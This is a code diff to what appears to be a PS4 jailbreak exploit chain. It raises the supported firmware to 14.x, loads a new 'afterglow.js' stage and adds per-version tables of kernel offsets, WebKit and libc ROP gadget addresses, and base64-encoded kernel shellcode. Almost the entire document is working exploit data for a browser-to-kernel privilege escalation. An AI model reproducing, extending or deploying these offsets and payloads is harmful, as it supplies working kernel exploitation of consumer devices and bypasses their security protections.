@@ -63,11 +63,10 @@ function get_syscall(id) {
 }
 
 async function exploit() {
-  if (version.major < 12 || (version.major === 12 && version.minor <= 2)) {
-    await load_script('src/lapse.js');
+  if (version.major < 14 || (version.major === 14 && version.minor <= 2)) {
+    await load_script('src/ps4/afterglow.js');
   } else {
-    throw new Error(`${version} exploit is WIP`);
-    //await load_script('src/lapse.js');
+    throw new Error(`${version} exploit is not supported !!`);
   }
 
   await exploit_main();
@@ -197,16 +196,19 @@ async function load_bin() {
 const impl_map = {
   9: {
     0: {
+      k_kl_lock: 0x3977f0,
       k_sysent_661: 0x1107f00,
       k_evf_cv_desc: 0x7f6f27,
       k_jmp_qword_ptr_rsi: 0x4c7ad,
-      k___stack_chk_guard: 0x274c010,
 
       k_shellcode:
         'uYIAAMAPMkjB4iCJwEgJwkiNikD+//8PIMBIJf///v8PIsC46wAAAL7rAAAAv+sAAABBuOsAAABBuesEAABBupDp//9IgcLtxQQAZomBdGhiAMaBzQoAAOvGgf0TJwDrxoFBFCcA68aBvRQnAOvGgQEVJwDrxoGtFicA68aBXRsnAOvGgS0cJwDrZomxX3FiAMeBkAQAAAAAAADGgcIEAADrZom5uQQAAGZEiYG1BAAAxoEGGgAA62ZEiYmLCwgAZkSJkcSuIwDGgX+2IwDrx4FAGyIASDHAw8aBKmMWADfGgS1jFgA3x4EgBRABAgAAAEiJkSgFEAHHgUwFEAEBAAAADyDASA0AAAEADyLADyDASCX///7/DyLAuOsGAABBu+tIAAAx0jH2ZomBQ1pBAL8BAAAASLhBg7+gBAAAAEG4AQAAAEiJgUtaQQC4BAAAAEG5SYv//2aJgV1aQQC4BAAAAGaJgWpaQQC4BQAAAGaJgYJaQQC4BQAAAGZEiZkBWkEAx4FZWkEASYuH0MaBX1pBAADHgWZaQQBJi7ewxoFsWkEAAMeBflpBAEmLh0DGgYRaQQAAx4GLWkEASYu3IGaJgY9aQQDGgZFaQQAAx4GjWkEASY2/wGaJkadaQQDGgalaQQAAx4GvWkEASY2/4GaJsbNaQQDGgbVaQQAAx4HCWkEASY2/AGaJucZaQQDGgchaQQAAx4HOWkEASY2/IGZEiYHSWkEAxoHUWkEAAGZEiYnfWkEAxoHhWkEA/w8gwEgNAAABAA8iwDHAww==',
 
       lk__error: 0xcb80,
       lc_strerror: 0x394f0,
+      get lc_getcontext() {
+        return libc_base.add(0x24f04);
+      },
 
       wk_pthread_create: 0x4648,
       wk_pthread_join: 0x4678,
@@ -270,11 +272,20 @@ const impl_map = {
       get wk_POP_RSP_RET() {
         return webkit_base.add(0x4e293);
       },
+      get wk_ADD_RAX_RDI_RET() {
+        return webkit_base.add(0x1299643);
+      },
+      get wk_MOV_RSP_RDI_RET() {
+        return webkit_base.add(0x2048062);
+      },
       get wk_MOV_QWORD_PTR_RDI_RAX_RET() {
         return webkit_base.add(0x613b);
       },
       get wk_MOV_RAX_QWORD_PTR_RDI_RET() {
         return webkit_base.add(0x22be90);
+      },
+      get wk_MOV_QWORD_PTR_RDI_RSI_RET() {
+        return webkit_base.add(0x1e7a470);
       },
       get wk_PUSH_QWORD_PTR_RBX_JMP_QWORD_PTR_RAX() {
         return webkit_base.add(0x2236a71);
@@ -328,6 +339,7 @@ const impl_map = {
       },
     },
     3: {
+      k_kl_lock: 0x3959f0,
       k_sysent_661: 0x1103f00,
       k_evf_cv_desc: 0x7f4ce7,
       k_jmp_qword_ptr_rsi: 0x5325b,
@@ -335,6 +347,7 @@ const impl_map = {
         'uYIAAMAPMkjB4iCJwEgJwkiNikD+//8PIMBIJf///v8PIsC46wAAAL7rAAAAv+sAAABBuOsAAABBuesEAABBupDp//9IgcKbMAUAZomBNEhiAMaBzQoAAOvGgX0QJwDrxoHBECcA68aBPREnAOvGgYERJwDrxoEtEycA68aB3RcnAOvGga0YJwDrZomxH1FiAMeBkAQAAAAAAADGgcIEAADrZom5uQQAAGZEiYG1BAAAxoEGGgAA62ZEiYmLCwgAZkSJkZSrIwDGgU+zIwDrx4EQGCIASDHAw8aB2mIWADfGgd1iFgA3x4EgxQ8BAgAAAEiJkSjFDwHHgUzFDwEBAAAADyDASA0AAAEADyLADyDASCX///7/DyLAuOsGAABBu+tIAAAx0jH2ZomBszlBAL8BAAAASLhBg7+gBAAAAEG4AQAAAEiJgbs5QQC4BAAAAEG5SYv//2aJgc05QQC4BAAAAGaJgdo5QQC4BQAAAGaJgfI5QQC4BQAAAGZEiZlxOUEAx4HJOUEASYuH0MaBzzlBAADHgdY5QQBJi7ewxoHcOUEAAMeB7jlBAEmLh0DGgfQ5QQAAx4H7OUEASYu3IGaJgf85QQDGgQE6QQAAx4ETOkEASY2/wGaJkRc6QQDGgRk6QQAAx4EfOkEASY2/4GaJsSM6QQDGgSU6QQAAx4EyOkEASY2/AGaJuTY6QQDGgTg6QQAAx4E+OkEASY2/IGZEiYFCOkEAxoFEOkEAAGZEiYlPOkEAxoFROkEA/w8gwEgNAAABAA8iwDHAww==',
     },
     0x50: {
+      k_kl_lock: 0x85ee0,
       k_sysent_661: 0x1100ee0,
       k_evf_cv_desc: 0x769a88,
       k_jmp_qword_ptr_rsi: 0x15a6d,
@@ -343,6 +356,9 @@ const impl_map = {
 
       lk__error: 0xbb60,
       lc_strerror: 0x357d0,
+      get lc_getcontext() {
+        return libc_base.add(0x21284);
+      },
 
       wk_pthread_create: 0x4748,
       wk_pthread_join: 0x4778,
@@ -395,11 +411,20 @@ const impl_map = {
       get wk_POP_RSP_RET() {
         return webkit_base.add(0x253e0);
       },
+      get wk_ADD_RAX_RDI_RET() {
+        return webkit_base.add(0x577619);
+      },
+      get wk_MOV_RSP_RDI_RET() {
+        return webkit_base.add(0x206b8e2);
+      },
       get wk_MOV_QWORD_PTR_RDI_RAX_RET() {
         return webkit_base.add(0x10c07);
       },
       get wk_MOV_RAX_QWORD_PTR_RDI_RET() {
         return webkit_base.add(0x232f2);
+      },
+      get wk_MOV_QWORD_PTR_RDI_RSI_RET() {
+        return webkit_base.add(0xb2350);
       },
       get wk_PUSH_QWORD_PTR_RBX_JMP_QWORD_PTR_RAX() {
         return webkit_base.add(0x36f464);
@@ -408,6 +433,7 @@ const impl_map = {
   },
   10: {
     0: {
+      k_kl_lock: 0x45b10,
       k_sysent_661: 0x110a980,
       k_evf_cv_desc: 0x7b5133,
       k_jmp_qword_ptr_rsi: 0x68b1,
@@ -416,6 +442,9 @@ const impl_map = {
 
       lk__error: 0x14f40,
       lc_strerror: 0x10d00,
+      get lc_getcontext() {
+        return libc_base.add(0xce5f4);
+      },
 
       wk_pthread_create: 0x20c8,
       wk_pthread_join: 0x2108,
@@ -468,11 +497,20 @@ const impl_map = {
       get wk_POP_RSP_RET() {
         return webkit_base.add(0x3a4af);
       },
+      get wk_ADD_RAX_RDI_RET() {
+        return webkit_base.add(0x413ddb);
+      },
+      get wk_MOV_RSP_RDI_RET() {
+        return webkit_base.add(0x2620744);
+      },
       get wk_MOV_QWORD_PTR_RDI_RAX_RET() {
         return webkit_base.add(0xc037);
       },
       get wk_MOV_RAX_QWORD_PTR_RDI_RET() {
         return webkit_base.add(0x7a170);
+      },
+      get wk_MOV_QWORD_PTR_RDI_RSI_RET() {
+        return webkit_base.add(0x52870);
       },
       get wk_PUSH_QWORD_PTR_RBX_JMP_QWORD_PTR_RAX() {
         return webkit_base.add(0x25ce448);
@@ -503,6 +541,7 @@ const impl_map = {
       },
     },
     0x50: {
+      k_kl_lock: 0x25e330,
       k_sysent_661: 0x110a5b0,
       k_evf_cv_desc: 0x7a7b14,
       k_jmp_qword_ptr_rsi: 0x50ded,
@@ -510,6 +549,9 @@ const impl_map = {
         'uYIAAMAPMkjB4iCJwEgJwkiNikD+//8PIMBIJf///v8PIsC46wQAAL7rBAAAv5Dp//9BuOsAAABmiYETMCEAuOsEAABBuesAAABBuusAAABmiYHsskcAQbvrAAAAuJDp//9IgcItDAUAZomxIzAhAGaJuUMwIQBmRImBtH1iAMaBzQoAAOvGgb1yDQDrxoEBcw0A68aBfXMNAOvGgcFzDQDrxoFtdQ0A68aBHXoNAOvGge16DQDrZkSJiZ+GYgDHgZAEAAAAAAAAxoHCBAAA62ZEiZG5BAAAZkSJmbUEAADGgcbBCADrZomB1CohAMeBiDAhAJDpPAHHgWCrLQBIMcDDxoEqxBkAN8aBLcQZADfHgdArEAECAAAASImR2CsQAceB/CsQAQEAAAAPIMBIDQAAAQAPIsAxwMM=',
 
       lk__error: 0x1470,
+      get lc_getcontext() {
+        return libc_base.add(0xce544);
+      },
 
       wk_pthread_create: 0x20d8,
       wk_pthread_join: 0x2118,
@@ -562,11 +604,20 @@ const impl_map = {
       get wk_POP_RSP_RET() {
         return webkit_base.add(0x9512b);
       },
+      get wk_ADD_RAX_RDI_RET() {
+        return webkit_base.add(0x5be99b);
+      },
+      get wk_MOV_RSP_RDI_RET() {
+        return webkit_base.add(0x2622ae4);
+      },
       get wk_MOV_QWORD_PTR_RDI_RAX_RET() {
         return webkit_base.add(0x18b1b);
       },
       get wk_MOV_RAX_QWORD_PTR_RDI_RET() {
         return webkit_base.add(0xc4260);
+      },
+      get wk_MOV_QWORD_PTR_RDI_RSI_RET() {
+        return webkit_base.add(0x763b0);
       },
       get wk_PUSH_QWORD_PTR_RBX_JMP_QWORD_PTR_RAX() {
         return webkit_base.add(0x25d0518);
@@ -575,6 +626,7 @@ const impl_map = {
   },
   11: {
     0: {
+      k_kl_lock: 0x58f10,
       k_sysent_661: 0x1109350,
       k_evf_cv_desc: 0x7fc26f,
       k_jmp_qword_ptr_rsi: 0x71a21,
@@ -634,11 +686,20 @@ const impl_map = {
       get wk_POP_RSP_RET() {
         return webkit_base.add(0x927d1);
       },
+      get wk_ADD_RAX_RDI_RET() {
+        return webkit_base.add(0x1059cb9);
+      },
+      get wk_MOV_RSP_RDI_RET() {
+        return webkit_base.add(0x2629398);
+      },
       get wk_MOV_QWORD_PTR_RDI_RAX_RET() {
         return webkit_base.add(0x97db);
       },
       get wk_MOV_RAX_QWORD_PTR_RDI_RET() {
         return webkit_base.add(0x2e5d4b);
+      },
+      get wk_MOV_QWORD_PTR_RDI_RSI_RET() {
+        return webkit_base.add(0x5220);
       },
       get wk_PUSH_QWORD_PTR_RBX_JMP_QWORD_PTR_RAX() {
         return webkit_base.add(0x25d6988);
@@ -657,8 +718,15 @@ const impl_map = {
       get wk_POP_R12_RET() {
         return webkit_base.add(0x90d813);
       },
+      get wk_MOV_RSP_RDI_RET() {
+        return webkit_base.add(0x26293a8);
+      },
+      get wk_PUSH_QWORD_PTR_RBX_JMP_QWORD_PTR_RAX() {
+        return webkit_base.add(0x25d6998);
+      }
     },
     0x50: {
+      k_kl_lock: 0xe6c20,
       k_sysent_661: 0x110a760,
       k_evf_cv_desc: 0x784318,
       k_jmp_qword_ptr_rsi: 0x704d5,
@@ -727,11 +795,20 @@ const impl_map = {
       get wk_POP_RSP_RET() {
         return webkit_base.add(0x6e975);
       },
+      get wk_ADD_RAX_RDI_RET() {
+        return webkit_base.add(0x347bb);
+      },
+      get wk_MOV_RSP_RDI_RET() {
+        return webkit_base.add(0x2af0b0e);
+      },
       get wk_MOV_QWORD_PTR_RDI_RAX_RET() {
         return webkit_base.add(0x8b1b);
       },
       get wk_MOV_RAX_QWORD_PTR_RDI_RET() {
         return webkit_base.add(0x8450);
+      },
+      get wk_MOV_QWORD_PTR_RDI_RSI_RET() {
+        return webkit_base.add(0xffe60);
       },
       get wk_PUSH_QWORD_PTR_RBX_JMP_QWORD_PTR_RAX() {
         return webkit_base.add(0xf10aae);
@@ -843,18 +920,27 @@ const impl_map = {
       get wk_POP_RSP_RET() {
         return webkit_base.add(0x60e44);
       },
+      get wk_ADD_RAX_RDI_RET() {
+        return webkit_base.add(0x132694);
+      },
+      get wk_MOV_RSP_RDI_RET() {
+        return webkit_base.add(0x2aedb3e);
+      },
       get wk_MOV_QWORD_PTR_RDI_RAX_RET() {
         return webkit_base.add(0x2b5cb);
       },
       get wk_MOV_RAX_QWORD_PTR_RDI_RET() {
         return webkit_base.add(0x4b720);
       },
+      get wk_MOV_QWORD_PTR_RDI_RSI_RET() {
+        return webkit_base.add(0x57450);
+      },
       get wk_PUSH_QWORD_PTR_RBX_JMP_QWORD_PTR_RAX() {
         return webkit_base.add(0x215eb2e);
       },
     },
     0x50: {
-      k_evf_cv_desc: 0x784858,
+      k_evf_cv_desc: null,
       k_shellcode:
         'uYIAAMAPMkjB4iCJwEgJwkiNikD+//8PIMBIJf///v8PIsC46wQAAL7rBAAAv5Dp//9BuOsAAABmiYHjdhsAuOsEAABBuesAAABBuusAAABmiYEswS8AQbvrAAAAuJDp//9IgcJxeQQAZomx83YbAGaJuRN3GwBmRImBNHtiAMaBzQoAAOvGgQ3UKwDrxoFR1CsA68aBzdQrAOvGgRHVKwDrxoG91isA68aBbdsrAOvGgT3cKwDrZkSJiR+EYgDHgZAEAAAAAAAAxoHCBAAA62ZEiZG5BAAAZkSJmbUEAADGgSYVOQDrZomBpHEbAMeBWHcbAJDpPAHHgaDYOwBIMcDDxoFapx8AN8aBXacfADfHgYAtEAECAAAASImRiC0QAceBrC0QAQEAAAAPIMBIDQAAAQAPIsAxwMM=',
 
@@ -870,6 +956,9 @@ const impl_map = {
       get wk_POP_R10_RET() {
         return webkit_base.add(0x0);
       },
+      get wk_MOV_RSP_RDI_RET() {
+        return webkit_base.add(0x2aedbbe);
+      },
       get wk_PUSH_QWORD_PTR_RBX_JMP_QWORD_PTR_RAX() {
         return webkit_base.add(0x215ebae);
       },
@@ -877,7 +966,7 @@ const impl_map = {
   },
   13: {
     0: {
-      k_evf_cv_desc: 0x7849d8,
+      k_jmp_qword_ptr_rsi: 0xcf7868,
       k_shellcode:
         'uYIAAMAPMkjB4iCJwEgJwkiNikD+//8PIMBIJf///v8PIsC46wQAAL7rBAAAv5Dp//9BuOsAAABmiYHjdhsAuOsEAABBuesAAABBuusAAABmiYFMwS8AQbvrAAAAuJDp//9IgcJxeQQAZomx83YbAGaJuRN3GwBmRImBhHtiAMaBzQoAAOvGgS3UKwDrxoFx1CsA68aB7dQrAOvGgTHVKwDrxoHd1isA68aBjdsrAOvGgV3cKwDrZkSJiW+EYgDHgZAEAAAAAAAAxoHCBAAA62ZEiZG5BAAAZkSJmbUEAADGgUYVOQDrZomBpHEbAMeBWHcbAJDpPAHHgcDYOwBIMcDDxoF6px8AN8aBfacfADfHgYAtEAECAAAASImRiC0QAceBrC0QAQEAAAAPIMBIDQAAAQAPIsAxwMM=',
 
@@ -932,31 +1021,43 @@ const impl_map = {
       get wk_POP_RSP_RET() {
         return webkit_base.add(0x6f017);
       },
+      get wk_ADD_RAX_RDI_RET() {
+        return webkit_base.add(0x251db);
+      },
+      get wk_MOV_RSP_RDI_RET() {
+        return webkit_base.add(0x2aef7ae);
+      },
       get wk_MOV_QWORD_PTR_RDI_RAX_RET() {
         return webkit_base.add(0x548b);
       },
       get wk_MOV_RAX_QWORD_PTR_RDI_RET() {
         return webkit_base.add(0xdeea0);
       },
+      get wk_MOV_QWORD_PTR_RDI_RSI_RET() {
+        return webkit_base.add(0x26320);
+      },
       get wk_PUSH_QWORD_PTR_RBX_JMP_QWORD_PTR_RAX() {
         return webkit_base.add(0x2289e8e);
       },
     },
+    2: {
+      k_shellcode:
+        'uYIAAMAPMkjB4iCJwEgJwkiNikD+//8PIMBIJf///v8PIsC46wQAAL7rBAAAv5Dp//9BuOsAAABmiYHzdhsAuOsEAABBuesAAABBuusAAABmiYFcwS8AQbvrAAAAuJDp//9IgcJxeQQAZomxA3cbAGaJuSN3GwBmRImBhHtiAMaBzQoAAOvGgT3UKwDrxoGB1CsA68aB/dQrAOvGgUHVKwDrxoHt1isA68aBndsrAOvGgW3cKwDrZkSJiW+EYgDHgZAEAAAAAAAAxoHCBAAA62ZEiZG5BAAAZkSJmbUEAADGgVYVOQDrZomBtHEbAMeBaHcbAJDpPAHHgdDYOwBIMcDDxoGKpx8AN8aBjacfADfHgYAtEAECAAAASImRiC0QAceBrC0QAQEAAAAPIMBIDQAAAQAPIsAxwMM=',
+    },
     0x50: {
-      k_evf_cv_desc: 0x785228,
       k_shellcode:
         'uYIAAMAPMkjB4iCJwEgJwkiNikD+//8PIMBIJf///v8PIsC46wQAAL7rBAAAv5Dp//9BuOsAAABmiYEDdxsAuOsEAABBuesAAABBuusAAABmiYGsxC8AQbvrAAAAuJDp//9IgcJxeQQAZomxE3cbAGaJuTN3GwBmRImBxH9iAMaBzQoAAOvGgU3UKwDrxoGR1CsA68aBDdUrAOvGgVHVKwDrxoH91isA68aBrdsrAOvGgX3cKwDrZkSJia+IYgDHgZAEAAAAAAAAxoHCBAAA62ZEiZG5BAAAZkSJmbUEAADGgRYZOQDrZomBxHEbAMeBeHcbAJDpPAHHgRDdOwBIMcDDxoGapx8AN8aBnacfADfHgYAtEAECAAAASImRiC0QAceBrC0QAQEAAAAPIMBIDQAAAQAPIsAxwMM=',
 
       lk__error: 0x1a0f0,
     },
     0x52: {
+      k_kl_lock: 0xe6c60,
       k_shellcode:
         'uYIAAMAPMkjB4iCJwEgJwkiNikD+//8PIMBIJf///v8PIsC46wQAAL7rBAAAv5Dp//9BuOsAAABmiYGjdxsAuOsEAABBuesAAABBuusAAABmiYGsyC8AQbvrAAAAuJDp//9IgcIQ1QQAZomxs3cbAGaJudN3GwBmRImBxINiAMaBzQoAAOvGge3UKwDrxoEx1SsA68aBrdUrAOvGgfHVKwDrxoGd1ysA68aBTdwrAOvGgR3dKwDrZkSJia+MYgDHgZAEAAAAAAAAxoHCBAAA62ZEiZG5BAAAZkSJmbUEAADGgRYdOQDrZomBZHIbAMeBGHgbAJDpPAHHgRDhOwBIMcDDxoE6qB8AN8aBPagfADfHgYAtEAECAAAASImRiC0QAceBrC0QAQEAAAAPIMBIDQAAAQAPIsAxwMM=',
     },
   },
   14: {
     0: {
-      k_evf_cv_desc: 0x7854e8,
       k_jmp_qword_ptr_rsi: 0x250be,
       k_shellcode:
         'uYIAAMAPMkjB4iCJwEgJwkiNikD+//8PIMBIJf///v8PIsC46wQAAL7rBAAAv5Dp//9BuOsAAABmiYFDehsAuOsEAABBuesAAABBuusAAABmiYFcyy8AQbvrAAAAuJDp//9IgcL+TgIAZomxU3obAGaJuXN6GwBmRImBhIZiAMaBzQoAAOvGgZ3XKwDrxoHh1ysA68aBXdgrAOvGgaHYKwDrxoFN2isA68aB/d4rAOvGgc3fKwDrZkSJiW+PYgDHgZAEAAAAAAAAxoHCBAAA62ZEiZG5BAAAZkSJmbUEAADGgcYfOQDrZomBBHUbAMeBuHobAJDpPAHHgcDjOwBIMcDDxoHaqh8AN8aB3aofADfHgYAtEAECAAAASImRiC0QAceBrC0QAQEAAAAPIMBIDQAAAQAPIsAxwMM=',
@@ -964,7 +1065,10 @@ const impl_map = {
       lk__error: 0x25e70,
     },
     2: {
-      k_evf_cv_desc: 0x785968,
+      k_kl_lock: 0xe6c30,
+      k_jmp_qword_ptr_rsi: 0xcf3f44,
+      k_shellcode:
+        'uYIAAMAPMkjB4iCJwEgJwkiNikD+//8PIMBIJf///v8PIsC46wQAAL7rBAAAv5Dp//9BuOsAAABmiYFjfBsAuOsEAABBuesAAABBuusAAABmiYG8zi8AQbvrAAAAuJDp//9IgcIboXwAZomxc3wbAGaJuZN8GwBmRImBBItiAMaBzQoAAOvGgZ3aKwDrxoHh2isA68aBXdsrAOvGgaHbKwDrxoFN3SsA68aB/eErAOvGgc3iKwDrZkSJie+TYgDHgZAEAAAAAAAAxoHCBAAA62ZEiZG5BAAAZkSJmbUEAADGgTYjOQDrZomBJHcbAMeB2HwbAJDpPAHHgZDnOwBIMcDDxoHarh8AN8aB3a4fADfHgYAtEAECAAAASImRiC0QAceBrC0QAQEAAAAPIMBIDQAAAQAPIsAxwMM=',
     },
   },
 };
